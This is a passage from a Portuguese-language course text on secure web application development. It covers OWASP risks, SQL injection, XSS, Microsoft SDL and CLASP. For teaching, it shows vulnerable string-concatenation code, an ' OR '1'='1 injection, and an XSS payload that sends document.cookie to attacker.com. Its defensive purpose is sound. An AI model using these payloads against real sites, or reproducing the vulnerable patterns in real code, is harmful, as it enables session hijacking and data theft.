+compra, por exemplo, onde uma lista de produtos a serem comprados é criada ao longo de
+vários pedidos e respostas HTTP trocados entre o navegador e o servidor.
+
+
+
+                                                                                                 15
+                             >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+4. Riscos nos desenvolvimento de
+aplicações Internet/Web
+    Aplicações Internet/Web, ou simplesmente aplicações web são grandes alvos de ataques
+de segurança atualmente, por isso, o foco dessa disciplina é em software na web. Segundo o
+SANS Institute (SANS, 2009)13 em seu documento The Top Cyber Security Risks :
+
+
+                             “Ataques contra [vulnerabilidades de] aplicações web constituem mais
+                             de 60% do total das tentativas observadas na Internet. Essas vulne-
+                             rabilidades estão sendo amplamente exploradas para converter web
+                             sites confiáveis em web sites maliciosos, que fornecem conteúdo ex-
+                             plorável no lado do cliente e vulnerabilidades em aplicações web ....”
+
+
+     O grande problema em relação às aplicações web é que a rede de comunicações pode estar se-
+gura, com firewall, controle de acesso, mas, mesmo assim, um usuário mal intencionado pode, através
+de entrada de dados em um formulário web, executar vários tipos de ataques que escapam completa-
+mente ao controle da equipe de segurança em redes. O problema da segurança das aplicações web,
+e a dificuldade que as abordagens de segurança em redes de computadores têm para alcançar essa
+segurança são descritos em mais detalhes em trabalhos como Paiva e Medeiros (2008). Durante os
+últimos anos, o número de vulnerabilidades descobertas em aplicações web tem sido muito maior
+do que o número de vulnerabilidades descobertas em sistemas operacionais e, como resultado, mais
+tentativas de exploração são registradas em aplicações web que em sistemas operacionais.
+     O emprego de técnicas de desenho e codificação de software ingênuas, que não conside-
+ram a possível malícia dos usuários na outra extremidade da aplicação, ou mesmo as possíveis
+vulnerabilidades introduzidas pelo uso de bibliotecas de código de origem duvidosa, tornam
+o problema cada vez mais evidente, fazendo com que o emprego de aplicações web por orga-
+nizações seja um negócio arriscado.
+    Os institutos de segurança na web atualizam continuamente suas listas com os tipos mais
+frequentes de riscos, ataques e vulnerabilidades em aplicações web. Como pode ser observado
+no gráfico da Figura 9, disponibilizado pelo OSVD (Open Source Vulnerability Database), os ata-
+ques de XSS (Cross-Site Scripting) e Injeção de SQL, CSRF (Cross-site request forgery), Inclusão de
+arquivo, DoS e overflow vem acontecendo com frequência ao longo dos anos.
+
+
+
+
+                           Figura 9: Vulnerabilidades. Fonte: (OSVDB, 2010)
+
+       13 SANS – SANS (SysAdmin, Audit, Network, Security) Institute www.sans.org
+
+
+                                                                                                      16
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+      Outras duas listas que apresentam diferentes riscos em aplicações web são: The Ten Most
+Critical Web Application Security Risk (OWASP, 2010) e Top 25 Most Dangerous Software Errors
+(Christey, 2010).
+    A lista dos Top Ten Most Critial Web Application Security Risk disponível pela OWASP é com-
+posta dos seguintes riscos (OWASP, 2010):
+    1.   Injeção: As falhas de injeção, em especial SQL Injection, são comuns em aplicações
+         Web. A injeção ocorre quando os dados fornecidos pelo usuário são enviados a um
+         interpretador com parte do comando ou consulta. A informação maliciosa fornecida
+         pelo atacante engana o interpretador que irá executar comandos mal intencionados
+         ou manipular informações.
+    2.   Cross-Site Scripting (XSS): Os furos XSS ocorrem sempre que uma aplicação obtém
+         as informações fornecidas pelo usuário e as envia de volta ao navegador sem realizar
+         validação ou codificação daquele conteúdo. O XSS permite aos atacantes executarem
+         scripts no navegador da vítima, o qual pode roubar sessões de usuário, modificar sites
+         Web, introduzir worms etc.
+    3.   Autenticação falha e Gerenciamento de Sessão: As credenciais de acesso e o token
+         de sessão não são protegidos apropriadamente com bastante frequência. Atacantes
+         comprometem senhas, chaves ou tokens de autenticação de forma a assumir a iden-
+         tidade de outros usuários.
+    4.   Referência Insegura Direta a Objetos: Uma referência direta a objeto ocorre quan-
+         do um desenvolvedor expõe a referência a um objeto implementado internamente,
+         como é o caso de arquivos, diretórios, registros da base de dados ou chaves, na forma
+         de uma URL ou parâmetro de formulário. Os atacantes podem manipular essas refe-
+         rências para acessar outros objetos sem autorização
+    5.   Cross Site Request Forgery (CSRF): Um ataque CSRF força o navegador da vítima, que
+         esteja autenticado em uma aplicação, a enviar uma requisição pré-autenticada a um
+         servidor Web vulnerável, que por sua vez força o navegador da vítima a executar uma
+         ação maliciosa para o atacante. O CSRF pode ser tão poderoso quanto a aplicação
+         Web que ele ataca.
+    6.   Erros de Configuração de Segurança: Atacantes acessam contam default, páginas não
+         usadas, falhas de não atualização em patchs, arquivo e diretórios não protegidos, com
+         objetivo de ter acesso não autorizado para conhecimento do sistema. Erro na confi-
+         guração de segurança pode acontecer em qualquer nível de uma pilha de aplicação,
+         incluindo a plataforma, servidor web, servidor de aplicação, framework e código cus-
+         tomizado. Desenvolvedores e administradores de rede necessitam trabalhar juntos
+         para garantir que a pilha de entrada seja configurada apropriadamente.
+    7.   Armazenamento Criptográfico Inseguro: As aplicações Web raramente utilizam fun-
+         ções criptográficas de forma adequada para proteção de informações e credenciais.
+         Os atacantes se aproveitam de informações mal protegidas para realizar roubo de
+         identidade e outros crimes, como fraudes de cartões de crédito.
+    8.   Falha de Restrição de Acesso à URL: Frequentemente, uma aplicação protege suas
+         funcionalidades críticas somente pela supressão de informações como links ou URLs
+         para usuários não autorizados. Os atacantes podem fazer uso dessa fragilidade para
+         acessar e realizar operações não autorizadas por meio do acesso direto às URLs.
+    9.   Insuficiente Proteção a nível de transporte: As aplicações frequentemente falham em
+         criptografar tráfego de rede quando se faz necessário proteger comunicações críti-
+         cas/confidenciais.
+    10. Redirecionamento e Encaminhamentos (Redirects and Forwards) não validados: Fre-
+        quentemente, aplicações web redirecionam e encaminham usuários para outras pá-
+        ginas e sites web, e usa dados não confiáveis, sem uma validação apropriada para
+        definir o destino. O atacante pode usar esse problema para redirecionar vítimas a sites
+        malware ou usar os encaminhamentos para acessar páginas não autorizadas.
+
+
+
+
+                                                                                                  17
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+     Os ataques de Injeção de código SQL e XSS estão também no topo da lista da OWASP, por
+isso são descritos com mais detalhes a seguir, adotando-se o formato de apresentação basea-
+do no documento da OWASP. A lista completa dos problemas é disponível em OWASP (2010).
+
+
+
+4.1 Injeção de SQL
+     Um ataque de injeção de SQL é um tipo específico de ataque de injeção, baseado na ex-
+ploração de características da linguagem SQL.
+
+
+
+    Ataque
+     O atacante envia um simples texto que explora a sintaxe do interpretador, frequentemen-
+te encontrado em consultas SQL.
+
+
+
+    Impacto
+     Um ataque de SQL Injection pode resultar em perda ou roubo de dados, negação de aces-
+so. Considerando o valor do negócio dos dados afetados o prejuízo pode ser muito grande.
+
+
+
+    Exemplo de um Ataque
+     Uma aplicação web usa diretamente dados não confiáveis enviados pelo navegador web, ob-
+tidos, por exemplo, por meio da string de consulta (QUERY) http, na construção do seguinte SQL:
+
+        String consulta_sql = “SELECT * FROM conta WHERE nome=’” +
+        request.getParameter(“nome”) +”’”;
+
+
+     Na linha de comando acima uma string com o comando SQL a ser executado pelo banco
+de dados é feita através da concatenação da cadeia de caracteres SELECT * FROM conta WHERE
+clienteID=’, juntamente com o valor do nome do cliente supostamente passado como parâme-
+tro na query da URL (ver seção 3.1). Ocorre que o atacante, em vez de passar apenas o nome
+do usuário, encaminha como query de entrada o trecho abaixo
+
+        nome=Maristela‘ OR ‘1’=’1
+
+
+    O uso do parâmetro recebido, sem validação prévia, produziria a seguinte consulta SQL
+
+
+        SELECT * FROM conta WHERE nome=’Maristela’ OR ‘1’=’1’
+
+
+     Como a consulta acima contém uma expressão lógica que é sempre verdadeira, visto que
+a primeira condição (nome = Maristela?) pode ser falsa, mas ‘1’ será sempre igual a ‘1’, a consul-
+ta retornará todos os registros de usuários da tabela conta, e não apenas o registro da pessoa
+de nome Maristela. A consequência desse ataque simplificado seria a perda de confidenciali-
+dade dos dados manipulados pela aplicação.
+
+
+
+
+                                                                                                     18
+                                >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+    Para se prevenir de ataques de SQL Injection deve-se utilizar:
+    1.        Sempre que possível, API seguras e parametrizadas para acesso a bancos de dados,
+              que já diminuem o risco desse ataque. São exemplos de tais APIs o Hibernate (Hiber-
+              nate 2010) e EJB (Oracle 2010).
+    2.        Se não existir uma API parametrizada, deve-se, antes de produzir qualquer comando
+              SQL por meio de concatenação de strings, analisar detalhadamente todas as entradas
+              de dados efetuadas pelos usuários, a fim de se retirar os caracteres especiais, usando
+              um analisador de sintaxe específico.
+    3.        “White list“ de validação de entrada, com a forma canônica apropriada, removendo
+              quaisquer caracteres espúrios. Isso não é completamente seguro, pois algumas apli-
+              cações requerem caracteres especiais como entrada, o que produz riscos de introdu-
+              zir negação de serviços em determinados sistemas.
+
+
+
+4.2 Cross-Site Scripting (XSS)
+    XSS, cross-site scripting, é um dos ataques mais predominantes e perigosos em aplicações
+web. Segundo Shristey (2010), tais ataques decorrem de uma combinação da natureza stateless
+do HTTP, da mistura de dados e scripts HTML, do uso de diversos esquemas de codificação e
+dos navegadores web com interface rica (feature-rich).
+
+
+
+    Ataque
+     O esquema abaixo, adaptado de Meunier (2005), sumariza a condição geral de execução
+de um ataque XSS. O ataque acontece quando uma aplicação web, do lado do servidor (Ex: Z),
+inclui nos dados de uma página web enviada para um usuário legítimo um conjunto de dados
+(chamado de envenenamento, na Figura 10) que foram previamente recebidos de um usuário
+malicioso (ex: Mallory). Tais dados usualmente contêm um Script Malicioso, que é executado
+inadvertidamente pelo navegador web do usuário legítimo. O script malicioso executado no
+computador do usuário legítimo poderá ser usado para enviar dados para outro sítio (ex: M),
+envolvendo roubo de cookies, identificadores de sessão, senhas, dados de formulários etc.
+
+
+
+
+                    Figura 10: Exemplo de Ataque XSS. Fonte: Adaptado de Meunier (2005).
+
+
+    Existem três tipos bem conhecidos de XSS (OWASP 2010): refletido, armazenado e inser-
+ção DOM, explicados a seguir14.
+     XSS refletido é de exploração fácil. Uma página contaminada pelo script malicioso refletirá
+para o sítio malicioso os dados fornecidos pelo usuário ao sítio legítimo, tais como, mensagens
+de erro, resultados de uma pesquisa ou outra resposta que inclua algum ou todos os dados de
+entrada de formulários.
+
+
+         14     Para explicações mais detalhadas ver http://www.owasp.org/index.php/Top_10_2010-A2-
+               -Cross-Site_Scripting_%28XSS%29.
+
+
+                                                                                                       19
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+     XSS armazenado envolve o envenenamento do sítio legítimo por dado hostil, o subse-
+quente armazenamento desse dado hostil em arquivo, banco de dados ou outros sistemas
+de suporte à informação no computador do servidor web e então, em um estágio avançado a
+apresentação do dado hostil aos usuários legítimos. Isso é perigoso em sistemas como blogs
+ou fóruns, onde uma grande quantidade de usuários acessará entradas de outros usuários.
+     Ataques XSS baseados em DOM (Document Object Model) ocorrem à página atacada que usa em
+seu código parâmetros passados na URL para gerar dinamicamente o seu conteúdo (Junior 2009).
+     Alternativamente, os ataques XSS podem ser uma mistura ou uma combinação dos três
+tipos. Comportamentos não padrão do navegador pode introduzir vetores de ataque. O XSS é
+potencialmente habilitado a partir de quaisquer componentes de script que o browser utilize.
+     Os ataques são frequentemente implementados em javascript, que é uma ferramenta po-
+derosa de codificação. O uso do javascript habilita o atacante a manipular qualquer aspecto da
+página a ser renderizada, incluindo a adição de novos elementos (como um espaço para login
+que encaminha credenciais para um site hostil), a manipulação de qualquer aspecto interno
+do DOM e a remoção ou modificação de forma de apresentação da página. O javascript permi-
+te o uso do XmlHttpRequest, que é tipicamente usado por sites que usam a tecnologia AJAX,
+um vetor comum para ataques XSS.
+
+
+
+    Impacto
+    Ataques XSS podem roubar sessão do usuário, desconfigurar sites web, inserir conteúdos
+hostis, redirecionar usuário entre outros.
+
+
+
+    Como Prevenir
+     A Prevenção do XSS requer que a guarda de dados não confiáveis (obtidos dos usuários)
+seja estritamente separada do conteúdo ativo a ser enviado para o navegador.
+    1.   Retirar todos os dados não confiáveis baseado no contexto do HTML.
+    2.   Validação de entrada ou “whitelist“, mas não é uma solução definitiva, as vezes é ne-
+         cessário que a aplicação aceite dados especiais como entrada.
+    3.   Utilizar recursos do próprio navegador que tenha política de segurança e defenda o
+         navegador contra ataques de XSS.
+
+
+
+    Exemplo de ataque XSS
+    Um servidor web usa entrada de dados não confiáveis na construção de suas páginas HTML.
+
+
+         (String) pagina += “<input name=’cartaocredito’ type=’TEXT‘
+         value=’” + request.getParameter(“CC”) + “’>”;
+
+
+    Perceba que o parâmetro CC é usado sem validação. O atacante introduz como valor para
+o parâmetro CC o seguinte:
+
+
+         ‘><script>document.location= ‘http://www.attacker.com/
+         cgi-bin/cookie.cgi? foo=’+document.cookie</script>’
+
+
+
+
+                                                                                                 20
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+    Isso gera uma página HTML que agora contém um script com o código abaixo
+
+
+        document.location= ‘http://www.attacker.com/cgi-bin/cookie.
+        cgi?foo=’+document.cookie
+
+
+    Quando o usuário receber a página gerada conforme o código acima, a execução do scrip
+causará o envio de todos os dados do cookie do usuário legítimo para o sítio ww.attacker.com.
+No cookie pode estar incluído o identificador único da sessão do usuário junto ao sítio web. Isso
+pode permitir ao atacante roubar a sessão do usuário junto ao servidor web, pois se o atacante
+enviar para o servidor web um cookie contendo o id de sessão roubado, o servidor web poderá
+reconhecer enganosamente o hacker como sendo um usuário legítimo.
+    Vários exemplos de ataques em sítios conhecidos, Google, Amazon, Yahoo podem ser en-
+contrado no sítio Xssed (http://www.xssed.com/).
+
+
+
+4.3 Outros riscos de ataques
+     Além dos dois tipos comuns de ataques descritos anteriormente, existem dezenas de ou-
+tras vulnerabilidades bastante comuns em software e um número ainda maior de formas de
+atacar tais vulnerabilidades. Vulnerabilidades de software possuem elevada capilaridade e apa-
+recem potencialmente em todas as partes do código onde há entrada e (ou) saída de dados.
+     Dado que as vulnerabilidades de segurança só recentemente começaram a ser exploradas,
+atualmente existe uma pequena quantidade de programadores que foi disciplinado acerca de
+aspectos de segurança no desenvolvimento de software. Introduzir atividades no processo de
+desenvolvimento de software que permitem reduzir um número de vulnerabilidades de software
+a um nível aceitável implica em uma mudança cultural profunda para quem analisa, codifica,
+testa e implanta aplicativos, e uma das soluções correntes consiste na introdução de segurança
+no desenvolvimento de software, conforme explorado a seguir, com foco em aplicações Web.
+
+
+
+
+                                                                                                    21
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+5. Segurança no Desenvolvimento de
+Aplicações e Software Seguro
+     As aplicações expostas à Internet/Web aumentam enormemente a possibilidades de ata-
+ques e exploração de suas vulnerabilidades. O conceito de software seguro passa a ganhar
+força a partir da necessidade de reduzir tais vulnerabilidades.
+
+
+
+5.1 Software Seguro
+    Um software seguro é um software livre de vulnerabilidades, que funciona da maneira pre-
+tendida e que essa maneira pretendida não compromete a segurança de outras propriedades
+requeridas do software, seu ambiente e as informações manipuladas por ele (DSH, 2006).
+    São propriedades de um software seguro (Braz, 2008; DHS, 2006):
+    •   Disponibilidade: o software deve estar sempre operacional e acessível para os usuá-
+        rios autorizados sempre que necessário.
+    •   Integridade: o software deve estar sempre protegido contra modificações não autorizadas.
+    •   Confidencialidade: no contexto da segurança do software, confidencialidade se aplica
+        para o próprio software e para os dados que ele manipula.
+
+     Duas propriedades adicionais associada aos usuários humanos podem ser requeridas para as
+entidades de software que agem como usuário, como agentes proxies e web services (DHS 2006):
+     •  Responsabilização: toda ação relevante de segurança de um “software-como-usuário”
+        (tradução livre de software-as-user) deve ser registrada e acompanhada, com atribui-
+        ção de responsabilidade. Nesse acompanhamento deve ser possível durante e depois
+        dos registros das ações ocorrem.
+    •   Não-repúdio: a habilidade de prevenir o software-como-usuário de negar responsabi-
+        lidade sobre ações desempenhadas.
+
+    Vejamos a seguir quais as abordagens atuais para garantir que tais pripriedades estejam
+presentes em um software, caracterizando-o como seguro.
+
+
+
+5.2 Desenvolvimento de Software Seguro
+      Como apresentado anteriormente o desenvolvimento de um software deve seguir um
+processo que envolve diferentes fases, desde a concepção até a instalação e evolução. O que
+acontece algumas vezes é que devido ao foco inicial do desenvolvimento de software ser fun-
+damentalmente no atendimento aos requisitos de funcionamento que satisfazem as neces-
+sidades evidentes e contratuais dos clientes e usuários, os critérios de segurança para tornar
+um software seguro muitas vezes só são realizados tardiamente, durante os testes e validação
+final do software. Isso porque nem os clientes nem os desenvolvedores estão preparados para
+tratar antecipadamente da questão. Satisfazer necessidades de segurança em uma fase tardia
+do desenvolvimento produz elevado impacto negativo sobre o projeto, resultando muitas ve-
+zes na produção e implantação de software inseguro, que contém um significativo número de
+vulnerabilidades capazes de serem exploradas por hackers.
+     Com a frequencia crescente de ataques desferidos contra as aplicações, tornam-se co-
+muns os problemas de segurança em sistemas de informação na internet web, como indispo-
+nibilidade, perda de integridade, perda de confidencialidade etc. Em função dessa realidade
+é muito importante que os requisitos de segurança sejam declarados desde o início de con-
+cepção do software. O custo de desenvolvimento de um software seguro diminui quando os
+critérios de segurança estão claramente descritos desde o início (ISO/IEC 17799, 2005).
+
+
+
+
+                                                                                                   22
+                             >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+     Segundo a ISO/IEC 17799:2005, todos os requisitos de segurança devem ser identificados
+na fase de levantamento de requisitos do projeto. Deve-se garantir que os requisitos de segu-
+rança sejam identificados e acordados antes da implementação do projeto.
+
+
+                             Controles introduzidos no estágio de projeto são significativamente
+                             mais baratos para implementar e manter do que aqueles incluídos du-
+                             rante ou após a implementação. ISO/IEC 17799:2005.
+
+
+     Uma proposta de inclusão de segurança no processo de desenvolvimento de software
+usado Banco Central do Brasil é descrita em Bastos (2010). Nessa proposta, baseada no mode-
+lo do Processo Unificado, o acompanhamento dos requisitos de segurança do sistema é feito
+desde a fase de concepção do software.
+     A seguir são apresentados dois dos modelos de processos de desenvolvimento de softwa-
+re seguro mais conhecidos, o SDL da Microsoft e o CLASP, especificado pela OWASP.
+
+
+
+5.2.1 – SDL
+     O SDL15 (Security Development Lifecycle) é um processo de desenvolvimento de software
+com segurança adotado pela Microsoft e descrito por Howard e Lipner (2006), Lipner e Ho-
+ward (2005) e Microsoft (2010). O SDL envolve a adição de uma série de atividades e produtos
+concentrados na produção de software seguro, desenvolvidas em cada fase do processo de
+desenvolvimento de software. Essas atividades e esses produtos incluem aspectos como: (i) o
+desenvolvimento de modelos de ameaças durante o design do software, (ii) o uso de ferramen-
+tas de verificação de código de análise estática durante a implementação e (iii) a realização de
+revisões de código e testes de segurança, entre outros.
+     O SDL propõe a modificação dos processos de uma organização de desenvolvimento de
+software através da integração de medidas que levam ao software seguro, adicionando pontos
+de verificação e produtos de segurança bem definidos.
+     O processo de desenvolvimento de software seguro, globalmente aceito na Microsoft, se-
+gue, em termos gerais, o fluxo mostrado na Figura 11, que é composto pelas fases de treina-
+mento, requisitos, design, implementação, verificação, lançamento e resposta.
+
+
+
+
+Figura 11. O processo de desenvolvimento de software seguro SDL da Microsoft. Fonte: (MICROSOFT, 2010).
+
+
+
+    Cada uma dessas fases é melhor descrita a seguir.
+
+
+
+
+      15 Veja informações detalhadas sobre o DSL em http://www.microsoft.com/security/sdl/default.aspx
+
+
+                                                                                                          23
+                               >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+5.2.1.1 Treinamento de Segurança
+    O treinamento de segurança envolve aplicação de treinamento básico e avançado aos
+membros da equipe de desenvolvimento de software, abordando aspectos como princípios,
+tendências em segurança e privacidade.
+     De acordo com Microsoft (2010), são conceitos básicos relativos ao desenvolvimento de
+aplicações com segurança e que devem ser abordados em treinamento:
+     •   O desenho seguro, envolvendo a redução da superfície de ataque16, a defesa em pro-
+         fundidade17, o princípio do privilégio mínimo18 e os defaults seguros19.
+    •     A modelagem de ameaças (SWIDERSKI e SNYDER, 2004), que consiste na realização
+          de estudos visando: analisar como um adversário ou atacante em potencial vê uma
+          aplicação; quais ativos de interesse estão presentes na aplicação e que também po-
+          deriam interessar ao atacante; quais os pontos de entrada da aplicação que podem
+          ser atacados; que caminhos de ataque poderiam ser usados pelo atacante; que vulne-
+          rabilidades poderiam ser exploradas pelo atacante; como solucionar ou mitigar tais
+          vulnerabilidades, e por fim; como fazer testes de segurança baseados no perfil de
+          ameaças levantado no modelo de ameaças.
+    •     A codificação segura, que envolve desenvolver capacidade construir código capaz de
+          resistir a ataques como: estouro de buffers (ver http://en.wikipedia.org/wiki/Buffer_
+          overflow), erros de aritmética de inteiros, cross site scripting, SQL Injection, deficiências
+          na criptografia e particularidades específicas da plataforma computacional utilizada
+          para desenvolvimento das aplicações.
+    •     Teste de segurança, que envolve equilibrar testes funcionais com os testes de segu-
+          rança, realizar testes baseados nos riscos e ameaças às quais a aplicação está sujeita,
+          aplicar metodologias de teste de software e automatizar os testes.
+    •     Questões de privacidade de informações pessoais.
+
+
+
+
+        16 Conforme a Wikipédia (http://en.wikipedia.org/wiki/Attack_surface) “a superfície de ataque de
+           um sistema de software é o código, dentro de um sistema computacional, que pode ser execu-
+           tado por usuários não autenticados. Isso inclui, mas não está limitado a campos de entrada de
+           dados de usuários, aos protocolos, às interfaces e aos serviços disponíveis no sistema.”
+        17 A defesa em profundidade é uma estratégia de origem militar, adaptada pela NSA dos EUA (ver
+           http://www.nsa.gov/ia/_files/support/defenseindepth.pdf ) ao ambiente de tecnologia da infor-
+           mação, e que visa obter segurança em ambientes altamente integrados com redes de compu-
+           tadores por meio da criação de múltiplas camadas de proteção. Segundo a Wikipédia (http://
+           en.wikipedia.org/wiki/Defense_in_depth_(computing)), são exemplos de camadas de proteção
+           para obtenção da defesa em profundidade: a segurança física, a autenticação e uso de senhas, o
+           hashing de senhas, antivírus, firewall, zonas de redes de computadores desmilitarizadas (DMZ),
+           sistemas de detecção de intrusão, filtragem de pacotes, VPNs, logs e auditoria, biometria, con-
+           trole de acesso temporizado e segurança por obscuridade.
+        18 O princípio do privilégio mínimo (ver http://en.wikipedia.org/wiki/Principle_of_least_privilege
+           e http://hissa.ncsl.nist.gov/rbac/paper/node5.html) requer que qualquer processo computa-
+           cional ou entidade ativa que esteja atuando em um espaço tenha acesso apenas aos recursos
+           necessários e suficientes para a realização de sua tarefa e não mais do que isso. O princípio do
+           privilégio mínimo é usualmente implementado através de controle de acessos.
+        19 O conceito Seguro por Padrão (secure by default) (ver http://en.wikipedia.org/wiki/Secure_by_
+           default) recomenda que os projetistas devam sempre considerar a possibilidade de haver falhas
+           de segurança no código que desenvolvem e, para minimizar os danos caso os invasores aces-
+           sem essas falhas, o estado default das diversas condições de funcionamento do software deve
+           sempre ser aquele no qual há o estado de maior segurança. Há discussões, no entanto, acerca de
+           que aspectos da segurança devam ser os mais priorizados: confidencialidade, disponibilidade
+           ou integridade.
+
+
+                                                                                                              24
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+5.2.1.2 Requisitos
+     Nessa fase os requisitos de segurança e privacidade da aplicação são analisados em maior
+detalhe e é produzida uma análise de custos visando determinar se os recursos necessários
+para melhorar a segurança e privacidade da aplicação estão compatíveis com os objetivos de
+negócio do projeto de software. Um dos pontos centrais nessa fase é o estabelecimento de
+um sistema para rastreamento dos bugs de segurança que devem ser classificados quanto aos
+efeitos que provocam sobre uma aplicação, as causas ou origens do efeito.
+
+
+
+5.2.1.3 Design
+    Nessa fase se realiza análise da superfície de ataque da aplicação e se produz um modelo
+de ameaças da aplicação.
+
+
+
+5.2.1.4 Implementação (Codificação Segura)
+    A implementação consiste na produção de código executável, usando-se uma ou mais lin-
+guagens de programação, sejam elas interpretadas ou compiladas. É preciso empregar técnicas
+de programação defensiva para desenvolver código que resista ao ataque de usuários hackers.
+     A forma mais comum de garantir que será produzido código seguro é por meio de ade-
+rência ao uso de padrões de codificação que reduzem a ocorrência de vulnerabilidades de
+código, chamados padrões de codificação segura, e da verificação de que os programadores a
+estão adotando. Tais padrões tendem a evitar a injeção de código e outros ataques.
+     Também se recomenda, para verificação, o uso de ferramentas de análise estática de códi-
+go20, que identificam formas de codificação propensas à introdução de vulnerabilidades.
+     De outra forma, a melhor estratégia é confiar na capacidade dos técnicos e reforçar a
+disciplina boa técnica de programação defensiva e codificação segura, que emprega técnicas
+anteriormente pouco usadas na prática. A Seção 4.3 aborda em mais detalhes os princípios da
+codificação segura e da programação defensiva.
+
+
+
+5.2.1.5 Verificação
+     Envolve a realização de testes, inspeções de código e análise de documentação do softwa-
+re, por meio de ferramentas automatizadas, como de análise estática de código, ou de técnicas
+manuais como inspeções de código e auditoria de configuração, dentre outras.
+
+
+
+5.2.1.6 Release (liberação de versões)
+     Durante a fase de release é produzido um plano de ação descrevendo como poderá se dar
+a resposta da equipe de tratamento de incidentes de segurança da informação, a eventualida-
+de de descoberta de uma vulnerabilidade de segurança da aplicação ou mesmo na ocorrência
+de um incidente de segurança.
+
+
+
+
+      20 Há controvérsias acerca da eficácia no uso de ferramentas de análise estática de código, como
+         discutidas em . É preciso também ter em mente que a quantidade de vulnerabilidades poten-
+         ciais encontradas por uma ferramenta de análise estática de código supera a capacidade da
+         equipe de desenvolvimento em responder a todos os problemas encontrados. Sem que haja um
+         processo de software bem estabelecido e planejado praticamente nada poderá ser feito.
+
+
+                                                                                                         25
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+5.2.1.7 Resposta
+     Envolve o tratamento de incidentes relacionados à aplicação. No texto sobre Tratamento
+de Incidentes esse tema será abordado com profundidade.
+
+
+
+5.2.2 – CLASP
+     Inicialmente desenvolvido pela empresa Secure Software, hoje sob a responsabilidade da
+OWASP, o CLASP (Comprehensive, Lightweight Application Security Process) é um conjunto de com-
+ponentes de processo dirigido por atividade e baseado em regras, que articula práticas para cons-
+trução de software seguro, permitindo o ciclo de vida de desenvolvimento do software SDLC (Sof-
+tware Delevopment LifeCicle) de maneira estruturada, com repetição e mensuração (OWASP 2006).
+     O CLASP é um conjunto de pedaços de processos que pode ser integrado a qualquer
+processo de desenvolvimento de software. Foi projetado para ser de fácil utilização. Tem um
+enfoque prescritivo, documentando as atividades que as organizações devem realizar, propor-
+cionando uma ampla riqueza de recursos de segurança que facilitam a implementação dessas
+atividades (OWASP 2011).
+    A estrutura do CLASP e as dependências entre os componentes do processo CLASP são
+organizados como se segue e descritos adiante:
+    •   Visões CLASP;
+    •    Recursos CLASP;
+    •    Caso de Uso de Vulnerabilidade.
+
+
+
+5.2.2.1 Visões CLASP
+    Um processo de desenvolvimento de software seguro CLASP pode ser analisado através
+de perspectivas de alto nível, chamadas Visões CLASP: Visão de Conceitos; Visão baseada em
+Regras; Visão de Avaliação de Atividades; Visão de Implementação de Atividades e Visão de
+Vulnerabilidade. A Figura 12 apresenta essas atividades e como elas se relacionam.
+     A Visão Conceitual (I) apresenta uma visão geral de como funciona o processo CLASP e como
+seus componentes interagem. São introduzidas as melhores práticas, a interação entre o CLASP e
+as políticas de segurança, alguns conceitos de segurança e os componentes do processo.
+     A Visão baseada em Regras (II) introduz as responsabilidades básicas de cada membro
+do projeto (gerente, arquiteto, especificador de requisitos, projetista, implementador, analista
+de testes e auditor de segurança) relacionando-os com as atividades propostas, assim como a
+especificação de quais são os requerimentos básicos para que cada função.
+     A Visão de Avaliação de Atividades (III) descreve o propósito de cada atividade, bem como
+o custo de implementação, a aplicabilidade, o impacto relativo, os riscos em caso de não apli-
+car a atividade.
+     A Visão de Implementação (IV) descreve o conteúdo das 24 atividades de segurança definidas
+pelo CLASP e identifica os responsáveis pela implementação, bem como as atividades relacionadas.
+     A Visão de Vulnerabilidades (V) possui um catálogo que descreve 104 tipos de vulnera-
+bilidades no desenvolvimento de software, divididas em cinco categorias: Erros de Tipo e Li-
+mites de Tamanho; Problemas do Ambiente; Erros de Sincronização e Temporização; Erros de
+Protocolo e Erros Lógicos em Geral. Nessa atividade também é realizada técnicas de mitigação
+e avaliação de risco. Assim como período de A & M (Avoidance e Mitigation) por fase do SDLC.
+
+
+
+
+                                                                                                    26
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+                    Figura 12: Visões CLASP. Fonte: Adaptado de OWASP (2006).
+
+
+
+
+5.2.2.2 Recursos CLASP
+    O processo CLASP suporta planejamento, implementação e desempenho para atividades
+de desenvolvimento de software relacionado com segurança. Os recursos do CLASP fornecem
+acesso para os artefatos que são especialmente úteis se seu projeto está usando ferramentas
+para o processo CLASP.
+      Os recursos CLASP são compostos por uma lista de onze artefatos. A Tabela 1 apresenta
+a lista de artefatos e com quais Visões esses recursos podem ser aplicados no Processo CLASP.
+Esses recursos estão documentados na especificação CLASP em OWASP, 2006.
+
+
+
+
+                                                                                                27
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+ Artefatos e Visões
+ Princípios Básicos em Segurança de aplicações (todas as Visões)
+ Exemplo de Princípios Básicos: Validação de Entrada (todas as Visões)
+ Exemplo de princípios Básicos Violação: Modelo penetração-e-patch (todas as Visões)
+ Serviços Essenciais de Segurança (todas as Visões; especialmente III)
+ Planilhas em Guia com Codificação de Exemplo (Visões II, III e IV)
+ Planilhas de Avaliação de Sistema (Visões III e IV)
+ Mapa de Caminhos Exemplo: Projetos Legados (Visão III)
+ Mapa de Caminho Exemplo: Começo de Novo Projeto (Visão III)
+ Criação do Plano de Engenharia de Processo (Visão III)
+ Formação da Equipe de Engenharia de Processo (Visão III)
+ Glossário de Equipe de Segurança (todas as Visões)
+
+                                Tabela 1. Lista de Artefatos no CLASP
+
+
+
+
+5.2.2.3 Caso de uso de Vulnerabilidades
+     Os Casos de Uso de Vulnerabilidade descrevem condições nas quais os serviços de segu-
+rança podem se tornar vulneráveis em aplicações de software. Os Casos de Uso fornecem aos
